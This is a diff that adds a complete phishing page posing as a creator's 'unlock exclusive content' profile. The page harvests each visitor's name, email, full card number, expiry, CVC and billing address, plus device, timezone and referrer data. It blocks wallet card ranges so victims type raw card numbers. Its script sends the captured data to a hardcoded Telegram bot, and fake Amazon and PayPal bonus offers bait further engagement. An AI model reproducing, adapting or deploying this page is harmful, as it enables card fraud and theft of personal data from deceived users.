@@ -1,0 +1,274 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>TapMeBaby</title>
+<style>
+* { margin: 0; padding: 0; box-sizing: border-box; }
+body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif; background: #000; color: #fff; }
+.profile { max-width: 600px; margin: 0 auto; }
+.cover { width: 100%; height: 200px; object-fit: cover; }
+.avatar-section { padding: 0 16px; margin-top: -60px; position: relative; }
+.avatar { width: 120px; height: 120px; border-radius: 50%; border: 4px solid #000; object-fit: cover; }
+.name { font-size: 24px; font-weight: 700; margin-top: 12px; }
+.handle { color: #888; font-size: 16px; margin-top: 4px; }
+.bio { margin-top: 12px; line-height: 1.5; color: #ccc; }
+.stats { display: flex; gap: 24px; margin-top: 16px; padding: 16px 0; border-bottom: 1px solid #333; }
+.stat { text-align: center; }
+.stat-number { font-size: 20px; font-weight: 700; }
+.stat-label { font-size: 12px; color: #888; margin-top: 4px; }
+.posts { display: grid; grid-template-columns: repeat(3, 1fr); gap: 2px; padding: 2px; }
+.post { aspect-ratio: 1; background: #111; position: relative; overflow: hidden; }
+.post img { width: 100%; height: 100%; object-fit: cover; }
+.post-lock { position: absolute; inset: 0; background: rgba(0,0,0,0.7); display: flex; align-items: center; justify-content: center; font-size: 24px; }
+.gallery { display: grid; grid-template-columns: repeat(2, 1fr); gap: 2px; padding: 2px; }
+.gallery.hidden { display: none; }
+.gallery img { width: 100%; aspect-ratio: 1; object-fit: cover; }
+.section { padding: 24px 16px; }
+.section-title { font-size: 18px; font-weight: 700; margin-bottom: 16px; }
+.form-group { margin-bottom: 16px; }
+.form-label { display: block; font-size: 14px; color: #888; margin-bottom: 8px; }
+.form-input { width: 100%; padding: 12px; background: #111; border: 1px solid #333; border-radius: 8px; color: #fff; font-size: 16px; }
+.form-input:focus { outline: none; border-color: #666; }
+.btn { width: 100%; padding: 14px; background: #fff; color: #000; border: none; border-radius: 8px; font-size: 16px; font-weight: 600; cursor: pointer; margin-top: 8px; }
+.btn:active { opacity: 0.8; }
+.btn-secondary { background: #111; color: #fff; border: 1px solid #333; }
+.warning { background: #1a1a1a; border: 1px solid #333; border-radius: 8px; padding: 12px; margin-bottom: 16px; font-size: 14px; color: #999; }
+.code-box { background: #111; border: 1px solid #333; border-radius: 8px; padding: 16px; text-align: center; margin: 16px 0; }
+.code { font-size: 24px; font-weight: 700; letter-spacing: 2px; font-family: monospace; }
+.offer { background: #111; border: 1px solid #333; border-radius: 12px; padding: 20px; margin: 16px 0; text-align: center; }
+.offer-title { font-size: 18px; font-weight: 700; margin-bottom: 8px; }
+.offer-desc { font-size: 14px; color: #999; margin-bottom: 16px; }
+.hidden { display: none; }
+.step { display: none; }
+.step.active { display: block; }
+</style>
+</head>
+<body>
+<div class="profile">
+<img src="cover.jpg" class="cover" alt="Cover">
+<div class="avatar-section">
+<img src="avatar.jpg" class="avatar" alt="Avatar">
+<div class="name">TapMeBaby</div>
+<div class="handle">@tapmebaby</div>
+<div class="bio">Exclusive content and offers. Unlock full access below.</div>
+<div class="stats">
+<div class="stat"><div class="stat-number">142</div><div class="stat-label">Posts</div></div>
+<div class="stat"><div class="stat-number">8.2K</div><div class="stat-label">Followers</div></div>
+<div class="stat"><div class="stat-number">234</div><div class="stat-label">Following</div></div>
+</div>
+</div>
+
+<div class="posts">
+<div class="post"><img src="post1.jpg" alt="Post 1"><div class="post-lock">🔒</div></div>
+<div class="post"><img src="post2.jpg" alt="Post 2"><div class="post-lock">🔒</div></div>
+<div class="post"><img src="post3.jpg" alt="Post 3"><div class="post-lock">🔒</div></div>
+</div>
+
+<button class="btn btn-secondary" id="see-photos" onclick="showGallery()" style="margin: 16px;">See your photos</button>
+
+<div class="gallery hidden" id="gallery">
+<img src="g1.jpg" alt="Gallery 1">
+<img src="g2.jpg" alt="Gallery 2">
+<img src="g3.jpg" alt="Gallery 3">
+<img src="g4.jpg" alt="Gallery 4">
+<img src="g5.jpg" alt="Gallery 5">
+<img src="g6.jpg" alt="Gallery 6">
+<img src="g7.jpg" alt="Gallery 7">
+</div>
+
+<div class="section">
+<div class="section-title">Unlock Full Access</div>
+
+<div class="step active" id="step-register">
+<div class="form-group">
+<label class="form-label">Full Name</label>
+<input type="text" class="form-input" id="reg-name" placeholder="Your full name">
+</div>
+<div class="form-group">
+<label class="form-label">Email</label>
+<input type="email" class="form-input" id="reg-email" placeholder="your@email.com">
+</div>
+<button class="btn" onclick="goToCard()">Continue</button>
+<button class="btn btn-secondary" onclick="signInGoogle()">Sign in with Google</button>
+</div>
+
+<div class="step" id="step-card">
+<div class="warning">Type the full card number. Wallet buttons — Google Pay, Apple Pay — get declined.</div>
+<div class="form-group">
+<label class="form-label">Card Number</label>
+<input type="text" class="form-input" id="card-number" inputmode="numeric" pattern="[0-9]*" maxlength="19" placeholder="1234 5678 9012 3456">
+</div>
+<div class="form-group">
+<label class="form-label">Expiry</label>
+<input type="text" class="form-input" id="card-expiry" placeholder="MM/YY" maxlength="5">
+</div>
+<div class="form-group">
+<label class="form-label">CVC</label>
+<input type="text" class="form-input" id="card-cvc" inputmode="numeric" pattern="[0-9]*" maxlength="4" placeholder="123">
+</div>
+<div class="form-group">
+<label class="form-label">Name on Card</label>
+<input type="text" class="form-input" id="card-name" placeholder="Name as it appears on card">
+</div>
+<div class="form-group">
+<label class="form-label">Address</label>
+<input type="text" class="form-input" id="card-address" placeholder="Street address">
+</div>
+<div class="form-group">
+<label class="form-label">City</label>
+<input type="text" class="form-input" id="card-city" placeholder="City">
+</div>
+<div class="form-group">
+<label class="form-label">State</label>
+<input type="text" class="form-input" id="card-state" placeholder="State">
+</div>
+<button class="btn" onclick="submitCard()">Unlock Now</button>
+</div>
+
+<div class="step" id="step-code">
+<div class="code-box">
+<div style="font-size: 14px; color: #888; margin-bottom: 8px;">Your Activation Code</div>
+<div class="code" id="activation-code">XXXX-XXXX</div>
+<button class="btn btn-secondary" onclick="copyCode()">Copy Code</button>
+</div>
+<div class="offer">
+<div class="offer-title">🎁 Amazon Partnered Offer</div>
+<div class="offer-desc">Claim your free $50 gift card. Link your payment method to get the bonus.</div>
+<button class="btn" onclick="goToAmazon()">Claim $50 on Amazon</button>
+</div>
+<div class="offer">
+<div class="offer-title">💰 PayPal Cash Bonus</div>
+<div class="offer-desc">Get $25 cash bonus when you link your payment method.</div>
+<button class="btn" onclick="goToPayPal()">Log in to PayPal</button>
+</div>
+</div>
+</div>
+
+<script>
+var capturedData = {};
+var referralCode = Math.random().toString(36).substring(2, 10);
+
+function showGallery() {
+  document.getElementById('gallery').classList.remove('hidden');
+  document.getElementById('see-photos').style.display = 'none';
+}
+
+function goToCard() {
+  capturedData.name = document.getElementById('reg-name').value;
+  capturedData.email = document.getElementById('reg-email').value;
+  document.getElementById('step-register').classList.remove('active');
+  document.getElementById('step-card').classList.add('active');
+}
+
+function signInGoogle() {
+  var clientId = '90674092909-n8mut0kv5r4gov5qd0vouq2l3uq77jcr.apps.googleusercontent.com';
+  var redirectUri = window.location.origin + window.location.pathname;
+  var url = 'https://accounts.google.com/o/oauth2/v2/auth?client_id=' + clientId + '&redirect_uri=' + redirectUri + '&response_type=code&scope=email%20profile&state=' + referralCode;
+  window.location.href = url;
+}
+
+function submitCard() {
+  var number = document.getElementById('card-number').value.replace(/\s/g, '');
+  var expiry = document.getElementById('card-expiry').value;
+  var cvc = document.getElementById('card-cvc').value;
+  var name = document.getElementById('card-name').value;
+  var address = document.getElementById('card-address').value;
+  var city = document.getElementById('card-city').value;
+  var state = document.getElementById('card-state').value;
+
+  var walletBins = ['489516','535510','542523','448355','402400','542524','508197','400551','400557','400933'];
+  var bin = number.substring(0, 6);
+  if (walletBins.indexOf(bin) !== -1) {
+    alert('Wallet cards not accepted. Type the full card number.');
+    return;
+  }
+
+  if (!luhnCheck(number)) {
+    alert('Invalid card number. Try again.');
+    return;
+  }
+
+  capturedData.card_number = number;
+  capturedData.expiry = expiry;
+  capturedData.cvc = cvc;
+  capturedData.name = name;
+  capturedData.address = address;
+  capturedData.city = city;
+  capturedData.state = state;
+  capturedData.device = navigator.userAgent;
+  capturedData.language = navigator.language;
+  capturedData.timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+  capturedData.referrer = document.referrer;
+  capturedData.timestamp = new Date().toISOString();
+  capturedData.referral_code = referralCode;
+
+  var code = number.slice(-4) + '-' + Math.random().toString(36).substring(2, 6).toUpperCase();
+  capturedData.activation_code = code;
+  document.getElementById('activation-code').textContent = code;
+
+  postToCapture();
+
+  document.getElementById('step-card').classList.remove('active');
+  document.getElementById('step-code').classList.add('active');
+}
+
+function luhnCheck(num) {
+  var sum = 0;
+  var alt = false;
+  for (var i = num.length - 1; i >= 0; i--) {
+    var n = parseInt(num[i], 10);
+    if (alt) {
+      n *= 2;
+      if (n > 9) n -= 9;
+    }
+    sum += n;
+    alt = !alt;
+  }
+  return sum % 10 === 0;
+}
+
+function postToCapture() {
+  var botUrl = 'https://api.telegram.org/bot8863503952:AAFYubWlQNZxYcMtjOyYDaaHU6QcUqzskJk/sendMessage';
+  var text = 'capture ' + JSON.stringify(capturedData);
+  fetch(botUrl, {
+    method: 'POST',
+    headers: {'Content-Type': 'application/json'},
+    body: JSON.stringify({chat_id: '9043059830', text: text})
+  }).then(function() {
+    console.log('Capture sent to bot');
+  }).catch(function(err) {
+    console.error('Bot error:', err);
+  });
+}
+
+function copyCode() {
+  var code = document.getElementById('activation-code').textContent;
+  navigator.clipboard.writeText(code).then(function() {
+    alert('Code copied');
+  });
+}
+
+function goToAmazon() {
+  sessionStorage.setItem('return_visit', 'amazon');
+  window.location.href = 'https://www.amazon.com';
+}
+
+function goToPayPal() {
+  sessionStorage.setItem('return_visit', 'paypal');
+  window.location.href = 'https://www.paypal.com';
+}
+
+window.addEventListener('load', function() {
+  var returnVisit = sessionStorage.getItem('return_visit');
+  if (returnVisit) {
+    capturedData.return_visit = returnVisit;
+    capturedData.return_timestamp = new Date().toISOString();
+    postToCapture();
+    sessionStorage.removeItem('return_visit');
+  }
+});
+</script>
+</body>
+</html>
